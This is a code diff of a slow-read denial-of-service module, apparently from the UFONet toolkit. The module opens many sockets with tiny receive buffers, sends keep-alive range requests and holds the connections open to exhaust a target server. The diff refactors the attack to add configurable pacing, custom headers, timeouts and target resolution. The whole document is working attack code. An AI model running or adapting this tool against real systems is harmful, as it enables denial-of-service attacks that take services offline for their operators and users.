@@ -12,10 +12,13 @@ Franklin St, Fifth Floor, Boston, MA  02110-1301  USA
 from core._target import target_host_port
 import socket, ssl, time, random, sys
 from urllib.parse import urlparse
+from core.mods._attack_common import AttackConfig, AttackError, resolve_target_ip, random_public_ip
 
 # UFONet Slow Read (TRACTOR) - LORIS-style but reading the response 1 byte at a time
 # holds the TCP window open by advertising a tiny receive window
-def tractorize(host, port, rounds, hold=30):
+def tractorize(host, port, rounds, hold=30, cfg=None):
+    if cfg is None:
+        cfg = AttackConfig()
     n=0
     use_tls = (port == 443)
     ctx = None
@@ -27,24 +30,24 @@ def tractorize(host, port, rounds, hold=30):
     try:
         for i in range(int(rounds)):
             n += 1
+            cfg.pace()
             try:
                 raw = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
                 raw.setsockopt(socket.SOL_SOCKET, socket.SO_RCVBUF, 256)
-                raw.settimeout(10)
+                raw.settimeout(cfg.connect_timeout(10))
                 raw.connect((host, port))
                 if use_tls:
                     sock = ctx.wrap_socket(raw, server_hostname=host)
                 else:
                     sock = raw
-                req = (
-                    "GET /?_=" + str(random.randint(1, 10**9)) + " HTTP/1.1\r\n"
-                    "Host: " + host + "\r\n"
-                    "User-Agent: Mozilla/5.0 UFONet-TRACTOR\r\n"
-                    "Accept: */*\r\n"
-                    "Connection: keep-alive\r\n"
-                    "Range: bytes=0-1\r\n"
-                    "\r\n"
-                )
+                headers = cfg.headers({'Accept': '*/*', 'Connection': 'keep-alive', 'Range': 'bytes=0-1'})
+                if 'User-Agent' not in headers:
+                    headers['User-Agent'] = 'Mozilla/5.0 UFONet-TRACTOR'
+                if 'Host' not in headers:
+                    headers['Host'] = host
+                req = ("GET /?_=" + str(random.randint(1, 10**9)) + " HTTP/1.1\r\n"
+                       + "".join(name + ": " + value + "\r\n" for name, value in headers.items())
+                       + "\r\n")
                 sock.sendall(req.encode('utf-8'))
                 socks.append(sock)
                 print("[Info] [AI] [TRACTOR] 'tractor beam' ["+str(n)+"] -> [CONNECTED!]")
@@ -72,7 +75,8 @@ def tractorize(host, port, rounds, hold=30):
             except Exception: pass
 
 class SLOWREAD(object):
-    def attacking(self, target, rounds):
+    def attacking(self, target, rounds, config=None):
+        cfg = config if config is not None else AttackConfig()
         print("[Info] [AI] Slow Read (TRACTOR) is ready to fire: [", rounds, "beams ]")
         target, port = target_host_port(target)
         if '/' in target:
@@ -84,8 +88,8 @@ class SLOWREAD(object):
             except Exception:
                 pass
         try:
-            socket.gethostbyname(target)
-        except Exception:
-            print("[Info] [AI] [TRACTOR] Could not resolve target -> [Aborting!]")
+            ip = resolve_target_ip(target, allow_private=cfg.allow_private)
+        except AttackError as _gate:
+            print("[Info] [AI] [TRACTOR] " + str(_gate) + " -> [Aborting!]")
             return
-        tractorize(target, port, rounds)
+        tractorize(ip, port, rounds, cfg=cfg)
